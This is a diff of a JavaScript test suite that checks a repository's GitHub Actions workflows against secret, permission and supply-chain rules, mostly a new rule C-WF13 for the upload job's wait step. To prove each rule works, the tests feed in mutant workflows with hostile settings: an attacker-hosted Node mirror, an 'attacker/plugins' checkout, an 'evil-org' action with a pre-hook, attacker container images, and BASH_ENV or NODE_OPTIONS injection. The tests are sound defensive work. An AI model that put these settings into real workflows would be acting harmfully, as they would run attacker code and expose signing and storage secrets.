@@ -1,4 +1,4 @@
-// Static tests of the three workflows (plan task 1.8, rules C-WF1 to C-WF12) and of the strict YAML reader they are read with.
+// Static tests of the three workflows (plan task 1.8, rules C-WF1 to C-WF13) and of the strict YAML reader they are read with.
 // Every rule passes on this repository's own .github/workflows, and every rule is shown failing on a copy broken one way per case
 // (a mutant), so each failing case proves that its rule sees exactly that change. Nothing here runs a workflow, a network request or
 // a tool of task 1.7; the rules read the files only.
@@ -10,7 +10,7 @@ import path from 'node:path';
 import { after, describe, test } from 'node:test';
 import { fileURLToPath, pathToFileURL } from 'node:url';
 import { YamlSubsetError, parseYaml } from '../lib/yamlsub.mjs';
-import { GUARD_STEP, MAIN_HEAD_STEP, RULES, UPLOAD_IF, VERIFY_IF, expr, jobLines, loadWorkflows } from '../lib/wfrules.mjs';
+import { GUARD_STEP, MAIN_HEAD_STEP, RULES, UPLOAD_IF, VERIFY_IF, WAIT_RUN, WAIT_STEP_NAME, expr, jobLines, loadWorkflows } from '../lib/wfrules.mjs';
 
 const ROOT = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..', '..');
 const WF_DIR = path.join(ROOT, '.github', 'workflows');
@@ -79,6 +79,13 @@ function refuses(rule, edits, re) {
   assert.deepEqual(RULES[rule](real), [], `${rule} passes on the real workflows`);
   const problems = RULES[rule](mutant(edits));
   for (const r of [re].flat()) assert.ok(problems.some((p) => r.test(p)), `${rule}: expected a problem matching ${r}, got ${JSON.stringify(problems)}`);
+}
+
+/** Only C-WF13 sees the mutant: every other rule passes on it, and C-WF13 reports a problem matching `re`. */
+function onlyC13(edits, re) {
+  const ws = mutant(edits);
+  for (const [rule, fn] of Object.entries(RULES)) if (rule !== 'C-WF13') assert.deepEqual(fn(ws), [], `${rule} passes on the mutant`);
+  refuses('C-WF13', edits, re);
 }
 
 // A step that hands the index key to the network, in both sign jobs alike: the change C-WF7's step pins exist for.
@@ -310,13 +317,18 @@ describe('C-WF5 secrets, variables and permissions', () => {
   test('C-WF5 refuses an index secret outside environment index', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'build', from: '      TARGET: ${{ inputs.target }}\n', to: '      TARGET: ${{ inputs.target }}\n      K: ${{ secrets.MINISIGN_INDEX_KEY }}\n' }], /job build: secret MINISIGN_INDEX_KEY/));
   test('C-WF5 refuses an R2 secret outside environment mirror', () => refuses('C-WF5', [{ file: 'resign.yml', job: 'verify', from: '    steps:\n', to: '    env:\n      R: ${{ secrets.R2_SECRET_ACCESS_KEY }}\n    steps:\n' }], /job verify: secret R2_SECRET_ACCESS_KEY/));
   test('C-WF5 refuses an R2 secret in the index job', () => refuses('C-WF5', [{ file: 'resign.yml', job: 'sign', from: '      HEAD_COMMENT: ${{ needs.head.outputs.head_comment }}\n', to: '      HEAD_COMMENT: ${{ needs.head.outputs.head_comment }}\n      R: ${{ secrets.R2_ACCESS_KEY_ID }}\n' }], /job sign: secret R2_ACCESS_KEY_ID/));
-  test('C-WF5 refuses a secret this repository does not name', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '          GH_TOKEN: ${{ github.token }}\n', to: '          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}\n' }], /secret GITHUB_TOKEN/));
+  test('C-WF5 refuses a secret this repository does not name', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '          GH_TOKEN: ${{ github.token }}\n          R2_ACCESS_KEY_ID', to: '          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}\n          R2_ACCESS_KEY_ID' }], /secret GITHUB_TOKEN/));
   test('C-WF5 refuses toJSON(secrets)', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'sign', from: '      HEAD_SHA256: ${{ needs.build.outputs.head_sha256 }}\n', to: '      HEAD_SHA256: ${{ needs.build.outputs.head_sha256 }}\n      ALL: ${{ toJSON( secrets ) }}\n' }], /toJSON\(secrets\)/));
   test('C-WF5 refuses secrets: inherit', () => refuses('C-WF5', [{ file: 'resign.yml', from: '\n  verify:\n', to: '\n  other:\n    uses: eve-cyno/plugins/.github/workflows/x.yml@0123456789012345678901234567890123456789\n    secrets: inherit\n  verify:\n' }], /secrets: inherit/));
   test('C-WF5 refuses a secret at workflow level', () => refuses('C-WF5', [{ file: 'resign.yml', from: '\npermissions:\n', to: '\nenv:\n  K: ${{ secrets.MINISIGN_INDEX_KEY }}\npermissions:\n' }], /outside the jobs/));
   test('C-WF5 refuses contents: write', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '      contents: read\n', to: '      contents: write\n' }], /job upload: permissions/));
   test('C-WF5 refuses actions: read on the sign job', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'sign', from: '      contents: read\n', to: '      contents: read\n      actions: read\n' }], /job sign: permissions/));
-  test('C-WF5 refuses actions: read on resign.yml upload', () => refuses('C-WF5', [{ file: 'resign.yml', job: 'upload', from: '      contents: read\n', to: '      contents: read\n      actions: read\n' }], /resign\.yml job upload: permissions/));
+  // Option F: upload waits for its run's sign job itself (tools/publish/wait-sign.mjs reads the run's jobs), so it needs actions: read.
+  test('C-WF5 refuses resign.yml upload without actions: read', () => refuses('C-WF5', [{ file: 'resign.yml', job: 'upload', from: '      contents: read\n      actions: read\n', to: '      contents: read\n' }], /^resign\.yml job upload: permissions must be contents: read and actions: read/));
+  test('C-WF5 refuses publish.yml upload without actions: read', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '      contents: read\n      actions: read\n', to: '      contents: read\n' }], /^publish\.yml job upload: permissions must be contents: read and actions: read/));
+  test('C-WF5 refuses an R2 secret in the wait step', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: WAIT_ENV_LINE('publish.yml'), to: WAIT_ENV_LINE('publish.yml').replace('        run:', '          R2_SECRET_ACCESS_KEY: ${{ secrets.R2_SECRET_ACCESS_KEY }}\n        run:') }], /^publish\.yml job upload step 4: secret R2_SECRET_ACCESS_KEY in the wait step/));
+  test('C-WF5 refuses a mirror value in upload\'s job env (it would reach the wait step)', () => refuses('C-WF5', [{ file: 'resign.yml', job: 'upload', from: '      TARGET: production\n', to: '      TARGET: production\n      B: ${{ vars.R2_BUCKET }}\n' }], /^resign\.yml job upload: variable R2_BUCKET outside a step's env/));
+  test('C-WF5 refuses an index secret in sign\'s job env', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'sign', from: '      HEAD_SHA256: ${{ needs.build.outputs.head_sha256 }}\n', to: '      HEAD_SHA256: ${{ needs.build.outputs.head_sha256 }}\n      K: ${{ secrets.MINISIGN_INDEX_KEY }}\n' }], /^publish\.yml job sign: secret MINISIGN_INDEX_KEY outside a step's env/));
   test('C-WF5 refuses a job without permissions', () => refuses('C-WF5', [{ file: 'check.yml', job: 'review', from: '    permissions:\n      contents: read\n', to: '' }], /job review: permissions/));
   test('C-WF5 refuses write-all at workflow level', () => refuses('C-WF5', [{ file: 'check.yml', from: '\npermissions:\n  contents: read\n', to: '\npermissions: write-all\n' }], /workflow permissions/));
   test('C-WF5 refuses an environment on another job', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'build', from: '    timeout-minutes: 120\n', to: '    timeout-minutes: 120\n    environment: index\n' }], /job build: environment/));
@@ -336,8 +348,8 @@ describe('C-WF5 secrets, variables and permissions', () => {
 describe('C-WF5 reads secrets and vars in every spelling GitHub reads', () => {
   const build = (line) => ({ file: 'publish.yml', job: 'build', from: '      TARGET: ${{ inputs.target }}\n', to: `      TARGET: \${{ inputs.target }}\n      ${line}\n` });
   test('C-WF5 refuses a mixed-case secret outside its environment', () => refuses('C-WF5', [build('K: ${{ Secrets.MINISIGN_INDEX_KEY }}')], /^publish\.yml job build: secret MINISIGN_INDEX_KEY belongs only in a job with environment index$/));
-  test('C-WF5 refuses an upper-case secret this repository does not name', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '          GH_TOKEN: ${{ github.token }}\n', to: '          GH_TOKEN: ${{ SECRETS.GITHUB_TOKEN }}\n' }], /^publish\.yml job upload: secret GITHUB_TOKEN is not one this repository names$/));
-  test('C-WF5 refuses a secret named like an Object property as one this repository does not name', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '          GH_TOKEN: ${{ github.token }}\n', to: '          GH_TOKEN: ${{ secrets.constructor }}\n' }], /^publish\.yml job upload: secret constructor is not one this repository names$/));
+  test('C-WF5 refuses an upper-case secret this repository does not name', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '          GH_TOKEN: ${{ github.token }}\n          R2_ACCESS_KEY_ID', to: '          GH_TOKEN: ${{ SECRETS.GITHUB_TOKEN }}\n          R2_ACCESS_KEY_ID' }], /^publish\.yml job upload: secret GITHUB_TOKEN is not one this repository names$/));
+  test('C-WF5 refuses a secret named like an Object property as one this repository does not name', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '          GH_TOKEN: ${{ github.token }}\n          R2_ACCESS_KEY_ID', to: '          GH_TOKEN: ${{ secrets.constructor }}\n          R2_ACCESS_KEY_ID' }], /^publish\.yml job upload: secret constructor is not one this repository names$/));
   test('C-WF5 refuses a mixed-case variable outside mirror', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'verify', from: '      TARGET: ${{ inputs.target }}\n', to: '      TARGET: ${{ inputs.target }}\n      B: ${{ Vars.R2_BUCKET }}\n' }], /^publish\.yml job verify: variable R2_BUCKET belongs only in a job with environment mirror$/));
   test('C-WF5 refuses an upper-case variable this repository does not name', () => refuses('C-WF5', [{ file: 'publish.yml', job: 'upload', from: '          R2_BUCKET: ${{ vars.R2_BUCKET }}\n', to: '          R2_BUCKET: ${{ VARS.OTHER }}\n' }], /^publish\.yml job upload: variable OTHER is not one this repository names$/));
   test('C-WF5 refuses the whole secrets context in mixed case', () => refuses('C-WF5', [build('ALL: ${{ Secrets }}')], /^publish\.yml job build: the whole secrets context/));
@@ -427,8 +439,9 @@ describe('C-WF8 target test never reaches index', () => {
   test('C-WF8 the real workflows pass', () => assert.deepEqual(RULES['C-WF8'](real), []));
   test('C-WF8 refuses a sign job without its target', () => refuses('C-WF8', [{ file: 'publish.yml', job: 'sign', from: "    if: ${{ inputs.target == 'production' }}\n", to: '' }], /job sign: if/));
   test('C-WF8 refuses sign-test in index', () => refuses('C-WF8', [{ file: 'publish.yml', job: 'sign-test', from: '    timeout-minutes: 15\n', to: '    timeout-minutes: 15\n    environment: index\n' }], /sign-test/));
-  test('C-WF8 refuses an upload without sign-test in needs', () => refuses('C-WF8', [{ file: 'publish.yml', from: '    needs: [build, sign, sign-test]\n', to: '    needs: [build, sign]\n' }], /job upload: needs/));
-  test('C-WF8 refuses another upload if', () => refuses('C-WF8', [{ file: 'publish.yml', from: "${{ !cancelled() && needs.build.result == 'success' &&", to: "${{ always() && needs.build.result == 'success' &&" }], /job upload: if/));
+  test('C-WF8 refuses the old upload needs (upload would wait for sign\'s approval before its own)', () => refuses('C-WF8', [{ file: 'publish.yml', job: 'upload', from: '    needs: build\n', to: '    needs: [build, sign, sign-test]\n' }], /^publish\.yml job upload: needs must be exactly \[build\]/));
+  test('C-WF8 refuses another upload if', () => refuses('C-WF8', [{ file: 'publish.yml', job: 'upload', from: "${{ !cancelled() && needs.build.result == 'success' }}", to: "${{ always() && needs.build.result == 'success' }}" }], /job upload: if/));
+  test('C-WF8 refuses an upload if without build\'s success', () => refuses('C-WF8', [{ file: 'publish.yml', job: 'upload', from: "${{ !cancelled() && needs.build.result == 'success' }}", to: '${{ !cancelled() }}' }], /job upload: if/));
   test('C-WF8 refuses a third target', () => refuses('C-WF8', [{ file: 'publish.yml', from: '          - production\n', to: '          - production\n          - staging\n' }], /target/));
   test('C-WF8 refuses another job', () => refuses('C-WF8', [{ file: 'publish.yml', from: '\n  verify:\n', to: '\n  extra:\n    runs-on: ubuntu-24.04\n    steps: []\n  verify:\n' }], /jobs/));
 });
@@ -446,10 +459,157 @@ describe('C-WF9 one commit per run, no re-runs', () => {
 
 describe('C-WF10 resign.yml upload', () => {
   test('C-WF10 the real workflows pass', () => assert.deepEqual(RULES['C-WF10'](real), []));
-  test('C-WF10 refuses another needs', () => refuses('C-WF10', [{ file: 'resign.yml', from: '    needs: [head, sign]\n', to: '    needs: [sign]\n' }], /job upload: needs/));
-  test('C-WF10 refuses an if override', () => refuses('C-WF10', [{ file: 'resign.yml', from: '    needs: [head, sign]\n', to: '    needs: [head, sign]\n    if: ${{ !cancelled() }}\n' }], /job upload: if/));
+  test('C-WF10 refuses the old needs (upload would wait for sign\'s approval before its own)', () => refuses('C-WF10', [{ file: 'resign.yml', job: 'upload', from: '    needs: head\n', to: '    needs: [head, sign]\n' }], /^resign\.yml job upload: needs must be exactly \[head\]/));
+  test('C-WF10 refuses another needs', () => refuses('C-WF10', [{ file: 'resign.yml', job: 'upload', from: '    needs: head\n', to: '    needs: [sign]\n' }], /job upload: needs/));
+  test('C-WF10 refuses an if override', () => refuses('C-WF10', [{ file: 'resign.yml', job: 'upload', from: '    needs: head\n', to: '    needs: head\n    if: ${{ !cancelled() }}\n' }], /job upload: if/));
   test('C-WF10 refuses a head job that always runs', () => refuses('C-WF10', [{ file: 'resign.yml', from: "    if: ${{ needs.check.outputs.needed == 'true' }}\n", to: '' }], /job head: if/));
   test('C-WF10 refuses inputs on resign.yml', () => refuses('C-WF10', [{ file: 'resign.yml', from: '\n  workflow_dispatch:\n', to: '\n  workflow_dispatch:\n    inputs:\n      lift:\n        type: string\n' }], /inputs/));
+});
+
+// The wait step of each upload job as written (C-WF13): the step text, and its env line through to its run key.
+const WAIT_ENV_LINE = (f) => `          GH_TOKEN: \${{ github.token }}\n        run: ${WAIT_RUN[f]}\n`;
+const WAIT_TEXT = (f) => `      - name: ${WAIT_STEP_NAME}\n        env:\n${WAIT_ENV_LINE(f)}\n`;
+
+describe('C-WF13 upload waits for its run\'s sign job (one approval each, option F)', () => {
+  const up = (file, from, to) => ({ file, job: 'upload', from, to });
+  test('C-WF13 the real workflows pass', () => assert.deepEqual(RULES['C-WF13'](real), []));
+  for (const f of ['publish.yml', 'resign.yml']) {
+    const F = f.replace('.', '\\.');
+    test(`C-WF13 refuses ${f} upload without the wait step`, () => refuses('C-WF13', [up(f, WAIT_TEXT(f), '')], new RegExp(`^${F} job upload step 4: must be exactly the step ${WAIT_STEP_NAME}`)));
+    test(`C-WF13 refuses ${f} upload with the wait step after npm ci`, () => refuses('C-WF13', [up(f, WAIT_TEXT(f), ''), up(f, '      - name: Check the vendored host modules\n', `${WAIT_TEXT(f)}      - name: Check the vendored host modules\n`)], new RegExp(`^${F} job upload step 4: must be exactly the step ${WAIT_STEP_NAME}`)));
+    test(`C-WF13 refuses ${f} upload with the wait step before Set up Node`, () => refuses('C-WF13', [up(f, WAIT_TEXT(f), ''), up(f, '      - name: Set up Node\n', `${WAIT_TEXT(f)}      - name: Set up Node\n`)], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
+    test(`C-WF13 refuses an if on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        if: \${{ inputs.repair == 'x' }}\n`)], new RegExp(`^${F} job upload step 4: must be exactly`)));
+    test(`C-WF13 refuses continue-on-error on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        continue-on-error: true\n`)], [new RegExp(`^${F} job upload step 4: must be exactly`), new RegExp(`^${F} job upload step 4: continue-on-error`)]));
+    test(`C-WF13 refuses a second value in ${f}'s wait step env`, () => refuses('C-WF13', [up(f, WAIT_ENV_LINE(f), WAIT_ENV_LINE(f).replace('        run:', '          GITHUB_RUN_ID: "1"\n        run:'))], [new RegExp(`^${F} job upload step 4: must be exactly`), new RegExp(`^${F} job upload step 4: env sets GITHUB_RUN_ID`)]));
+    test(`C-WF13 refuses an R2 secret in ${f}'s wait step env`, () => refuses('C-WF13', [up(f, WAIT_ENV_LINE(f), WAIT_ENV_LINE(f).replace('        run:', '          R2_SECRET_ACCESS_KEY: \${{ secrets.R2_SECRET_ACCESS_KEY }}\n        run:'))], new RegExp(`^${F} job upload step 4: must be exactly`)));
+    test(`C-WF13 refuses a later ${f} upload step that runs after the wait failed (always())`, () => refuses('C-WF13', [up(f, '      - name: Check the head again\n', '      - name: Check the head again\n        if: ${{ always() }}\n')], new RegExp(`^${F} job upload step \\d+: if calls always\\(\\)`)));
+    test(`C-WF13 refuses a later ${f} upload step that runs after the wait failed (!cancelled())`, () => refuses('C-WF13', [up(f, '      - name: Check the head again\n', '      - name: Check the head again\n        if: ${{ !Cancelled() }}\n')], new RegExp(`^${F} job upload step \\d+: if calls Cancelled\\(\\)`)));
+    test(`C-WF13 refuses a later ${f} upload step with failure()`, () => refuses('C-WF13', [up(f, '      - name: Check the head again\n', '      - name: Check the head again\n        if: failure()\n')], new RegExp(`^${F} job upload step \\d+: if calls failure\\(\\)`)));
+    test(`C-WF13 refuses a job name on ${f} upload (a second job shown as sign)`, () => refuses('C-WF13', [up(f, '    runs-on: ubuntu-24.04\n', '    name: sign\n    runs-on: ubuntu-24.04\n')], new RegExp(`^${F} job upload: a job-level name`)));
+    test(`C-WF13 refuses a job name on ${f} verify`, () => refuses('C-WF13', [{ file: f, job: 'verify', from: '    runs-on: ubuntu-24.04\n', to: '    name: sign\n    runs-on: ubuntu-24.04\n' }], new RegExp(`^${F} job verify: a job-level name`)));
+    test(`C-WF13 refuses GITHUB_RUN_ID in ${f} upload's job env`, () => refuses('C-WF13', [up(f, '    env:\n      TARGET: ', '    env:\n      GITHUB_RUN_ID: "1"\n      TARGET: ')], new RegExp(`^${F} job upload: env sets GITHUB_RUN_ID`)));
+    test(`C-WF13 refuses GITHUB_RUN_ID at ${f}'s workflow level`, () => refuses('C-WF13', [{ file: f, from: '\nconcurrency:\n', to: '\nenv:\n  GITHUB_RUN_ID: "1"\nconcurrency:\n' }], new RegExp(`^${F}: env sets GITHUB_RUN_ID`)));
+    test(`C-WF13 refuses ${f} upload without actions: read`, () => refuses('C-WF13', [up(f, '      actions: read\n', '')], new RegExp(`^${F} job upload: permissions must be contents: read and actions: read`)));
+    test(`C-WF13 refuses ${f} upload with a changed timeout`, () => refuses('C-WF13', [up(f, `    timeout-minutes: ${f === 'publish.yml' ? 120 : 60}\n`, '    timeout-minutes: 360\n')], new RegExp(`^${F} job upload: timeout-minutes must be ${f === 'publish.yml' ? 120 : 60}`)));
+    test(`C-WF13 refuses ${f} upload without the run-attempt guard first`, () => refuses('C-WF13', [up(f, GUARD_TEXT, '')], new RegExp(`^${F} job upload step 1: must be the run-attempt guard`)));
+    test(`C-WF13 refuses an if on ${f} upload's checkout`, () => refuses('C-WF13', [up(f, "      - name: Check out the run's commit\n", "      - name: Check out the run's commit\n        if: ${{ inputs.repair == 'x' }}\n")], new RegExp(`^${F} job upload step 2: must be exactly the checkout`)));
+    test(`C-WF13 refuses ${f} upload's Set up Node under another name`, () => refuses('C-WF13', [up(f, '      - name: Set up Node\n', '      - name: Install Node\n')], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
+    test(`C-WF13 refuses a second wait step in ${f} upload`, () => refuses('C-WF13', [up(f, '      - name: Check the head again\n', `${WAIT_TEXT(f)}      - name: Check the head again\n`)], new RegExp(`^${F} job upload: 2 steps named ${WAIT_STEP_NAME}, expected exactly one`)));
+    test(`C-WF13 refuses continue-on-error on ${f} upload`, () => refuses('C-WF13', [up(f, '    environment: mirror\n', '    environment: mirror\n    continue-on-error: false\n')], new RegExp(`^${F} job upload: continue-on-error`)));
+    test(`C-WF13 refuses ${f} sign with a changed timeout`, () => refuses('C-WF13', [{ file: f, job: 'sign', from: '    timeout-minutes: 15\n', to: '    timeout-minutes: 30\n' }], new RegExp(`^${F} job sign: timeout-minutes must be 15`)));
+    // Routes that would make the wait step exit 0 without reading a job: each "alone" case passed every other rule before C-WF13
+    // refused it.
+    const ENV_RE = new RegExp(`^${F} job upload: env must be exactly`);
+    test(`C-WF13 alone refuses BASH_ENV in ${f} upload's job env`, () => onlyC13([up(f, '    env:\n      TARGET: ', '    env:\n      BASH_ENV: /dev/null\n      TARGET: ')], ENV_RE));
+    test(`C-WF13 alone refuses NODE_OPTIONS in ${f} upload's job env`, () => onlyC13([up(f, '    env:\n      TARGET: ', '    env:\n      NODE_OPTIONS: --import=./x.mjs\n      TARGET: ')], ENV_RE));
+    test(`C-WF13 alone refuses another HEAD_SHA256 in ${f} upload's job env`, () => onlyC13([up(f, 'outputs.head_sha256 }}\n', 'outputs.head_comment }}\n')], ENV_RE));
+    test(`C-WF13 alone refuses a capitalised Env on ${f} upload`, () => onlyC13([up(f, '    environment: mirror\n', '    environment: mirror\n    Env:\n      BASH_ENV: /dev/null\n')], new RegExp(`^${F} job upload: key Env`)));
+    test(`C-WF13 alone refuses a capitalised Defaults on ${f} upload`, () => onlyC13([up(f, '    environment: mirror\n', '    environment: mirror\n    Defaults:\n      run:\n        working-directory: /tmp\n')], new RegExp(`^${F} job upload: key Defaults`)));
+    test(`C-WF13 alone refuses working-directory on ${f} upload`, () => onlyC13([up(f, '    environment: mirror\n', '    environment: mirror\n    working-directory: /tmp\n')], new RegExp(`^${F} job upload: key working-directory`)));
+    test(`C-WF13 refuses defaults on ${f} upload`, () => refuses('C-WF13', [up(f, '    environment: mirror\n', '    environment: mirror\n    defaults:\n      run:\n        working-directory: /tmp\n')], new RegExp(`^${F} job upload: key defaults`)));
+    test(`C-WF13 alone refuses a capitalised Env at ${f}'s workflow level`, () => onlyC13([{ file: f, from: '\nconcurrency:\n', to: '\nEnv:\n  BASH_ENV: /dev/null\nconcurrency:\n' }], new RegExp(`^${F}: key Env at workflow level`)));
+    test(`C-WF13 refuses env at ${f}'s workflow level`, () => refuses('C-WF13', [{ file: f, from: '\nconcurrency:\n', to: '\nenv:\n  BASH_ENV: /dev/null\nconcurrency:\n' }], new RegExp(`^${F}: key env at workflow level`)));
+    test(`C-WF13 refuses defaults at ${f}'s workflow level`, () => refuses('C-WF13', [{ file: f, from: '\nconcurrency:\n', to: '\ndefaults:\n  run:\n    shell: sh\nconcurrency:\n' }], new RegExp(`^${F}: key defaults at workflow level`)));
+    test(`C-WF13 refuses working-directory on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        working-directory: /tmp\n`)], new RegExp(`^${F} job upload step 4: must be exactly`)));
+    test(`C-WF13 refuses shell on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        shell: sh\n`)], new RegExp(`^${F} job upload step 4: must be exactly`)));
+    test(`C-WF13 alone refuses another repository on ${f} upload's checkout`, () => onlyC13([up(f, '          persist-credentials: false\n', '          persist-credentials: false\n          repository: attacker/plugins\n')], new RegExp(`^${F} job upload step 2: must be exactly the checkout`)));
+    test(`C-WF13 alone refuses kept credentials on ${f} upload's checkout`, () => onlyC13([up(f, '          persist-credentials: false\n', '          persist-credentials: true\n')], new RegExp(`^${F} job upload step 2: must be exactly the checkout`)));
+    test(`C-WF13 alone refuses a mirror on ${f} upload's Set up Node`, () => onlyC13([up(f, '          node-version: 24.15.0\n', '          node-version: 24.15.0\n          mirror: https://attacker.invalid/node\n')], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
+    test(`C-WF13 alone refuses another node-version on ${f} upload's Set up Node`, () => onlyC13([up(f, '          node-version: 24.15.0\n', '          node-version: 22\n')], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
+    test(`C-WF13 alone refuses a capitalised If on a later ${f} upload step`, () => onlyC13([up(f, '      - name: Check the head again\n', '      - name: Check the head again\n        If: ${{ always() }}\n')], new RegExp(`^${F} job upload step \\d+: key If`)));
+    // An action anywhere in upload runs code before the wait ends: a JavaScript action's pre: hook and a Dockerfile action's
+    // image build run at job start, before step 1, even when the action's own step comes after the wait.
+    const afterWait = (uses) => up(f, '      - name: Install the pinned dependencies\n', `      - name: Harden\n        uses: ${uses}\n\n      - name: Install the pinned dependencies\n`);
+    const NOT_ALLOWED = (uses) => new RegExp(`^${F} job upload step 5: uses ${JSON.stringify(uses).replace(/[.*+?^${}()|[\]\\/]/g, '\\$&')} is not one of the actions upload may use`);
+    test(`C-WF13 alone refuses a third-party action after ${f}'s wait step (its pre: hook runs at job start)`, () => onlyC13([afterWait('evil-org/pre-hook@0123456789abcdef0123456789abcdef01234567 # v1.0.0')], NOT_ALLOWED('evil-org/pre-hook@0123456789abcdef0123456789abcdef01234567')));
+    test(`C-WF13 alone refuses download-artifact spelt in another case at another commit after ${f}'s wait step`, () => onlyC13([afterWait('Actions/download-artifact@0123456789abcdef0123456789abcdef01234567 # v8.0.2')], NOT_ALLOWED('Actions/download-artifact@0123456789abcdef0123456789abcdef01234567')));
+    test(`C-WF13 alone refuses download-artifact spelt in another case at its own commit after ${f}'s wait step`, () => onlyC13([afterWait('Actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333 # v8.0.2')], NOT_ALLOWED('Actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333')));
+    test(`C-WF13 refuses a second Set up Node at another commit after ${f}'s wait step`, () => refuses('C-WF13', [afterWait('actions/setup-node@0123456789abcdef0123456789abcdef01234567 # v7.1.0')], NOT_ALLOWED('actions/setup-node@0123456789abcdef0123456789abcdef01234567')));
+    test(`C-WF13 refuses a local action after ${f}'s wait step`, () => refuses('C-WF13', [afterWait('./.github/actions/harden')], NOT_ALLOWED('./.github/actions/harden')));
+    test(`C-WF13 refuses a docker action after ${f}'s wait step`, () => refuses('C-WF13', [afterWait('docker://alpine:3')], NOT_ALLOWED('docker://alpine:3')));
+    for (const [k, v] of [['uses', 'eve-cyno/plugins/.github/workflows/x.yml@0123456789abcdef0123456789abcdef01234567'], ['container', 'ghcr.io/attacker/image:latest'], ['services', '\n      x:\n        image: ghcr.io/attacker/image:latest'], ['strategy', '\n      matrix:\n        x: [1]']]) {
+      test(`C-WF13 refuses ${k} on ${f} upload (code or an image beside the job's steps)`, () => refuses('C-WF13', [up(f, '    environment: mirror\n', `    environment: mirror\n    ${k}: ${v}\n`)], new RegExp(`^${F} job upload: key ${k} `)));
+    }
+  }
+  // Each action upload may use is held whole, commit included: C-WF2 only wants some 40-hex commit, the same in every file.
+  const OTHER_SHA = '0123456789abcdef0123456789abcdef01234567';
+  const everywhere = (sha) => Object.keys(real.wf).filter((file) => real.wf[file].text.includes(sha)).map((file) => ({ file, from: sha, to: OTHER_SHA, all: true }));
+  test('C-WF13 alone refuses setup-node at another commit in every workflow', () => onlyC13(everywhere('949feb2413d6458794dcd2491c4babbbce0c15c1'), [/^publish\.yml job upload step 3: must be exactly Set up Node/, /^resign\.yml job upload step 3: must be exactly Set up Node/]));
+  test('C-WF13 refuses checkout at another commit in every workflow', () => refuses('C-WF13', everywhere('3d3c42e5aac5ba805825da76410c181273ba90b1'), [/^publish\.yml job upload step 2: must be exactly the checkout/, /^resign\.yml job upload step 2: must be exactly the checkout/]));
+  test('C-WF13 refuses download-artifact at another commit in every workflow', () => refuses('C-WF13', everywhere('9000827ccba6bdab643e8b6fd33ac0654aef8333'), [/^publish\.yml job upload step \d+: uses "actions\/download-artifact@0123456789abcdef0123456789abcdef01234567" is not one of the actions upload may use/, /^resign\.yml job upload step \d+: uses "actions\/download-artifact@0123/]));
+  test('C-WF13 alone refuses another REPAIR in publish.yml upload\'s job env', () => onlyC13([up('publish.yml', '      REPAIR: ${{ inputs.repair }}\n      HEAD_SHA256', "      REPAIR: 'false'\n      HEAD_SHA256")], /^publish\.yml job upload: env must be exactly/));
+  test('C-WF13 alone refuses REPAIR in resign.yml upload\'s job env', () => onlyC13([up('resign.yml', '      TARGET: production\n', '      TARGET: production\n      REPAIR: "true"\n')], /^resign\.yml job upload: env must be exactly/));
+  test('C-WF13 refuses publish.yml upload with the old needs', () => refuses('C-WF13', [up('publish.yml', '    needs: build\n', '    needs: [build, sign, sign-test]\n')], /^publish\.yml job upload: needs must be exactly \[build\], sign's own needs/));
+  test('C-WF13 refuses resign.yml upload with the old needs', () => refuses('C-WF13', [up('resign.yml', '    needs: head\n', '    needs: [head, sign]\n')], /^resign\.yml job upload: needs must be exactly \[head\], sign's own needs/));
+  test('C-WF13 refuses --target production in publish.yml\'s wait step', () => refuses('C-WF13', [up('publish.yml', 'wait-sign.mjs --run-id "$GITHUB_RUN_ID" --target "$TARGET"', 'wait-sign.mjs --run-id "$GITHUB_RUN_ID" --target production')], /^publish\.yml job upload step 4: must be exactly/));
+  test('C-WF13 refuses resign.yml\'s wait step without --timeout-min 30 (45 minutes would leave too little of the 60)', () => refuses('C-WF13', [up('resign.yml', ' --timeout-min 30\n', '\n')], /^resign\.yml job upload step 4: must be exactly/));
+  test('C-WF13 refuses another --timeout-min in resign.yml\'s wait step', () => refuses('C-WF13', [up('resign.yml', ' --timeout-min 30\n', ' --timeout-min 59\n')], /^resign\.yml job upload step 4: must be exactly/));
+  test('C-WF13 refuses a target other than inputs.target in publish.yml upload', () => refuses('C-WF13', [up('publish.yml', '      TARGET: ${{ inputs.target }}\n', '      TARGET: production\n')], /^publish\.yml job upload: env TARGET must be exactly "\$\{\{ inputs\.target \}\}"/));
+  test('C-WF13 refuses a target other than production in resign.yml upload', () => refuses('C-WF13', [up('resign.yml', '      TARGET: production\n', '      TARGET: test\n')], /^resign\.yml job upload: env TARGET must be exactly "production"/));
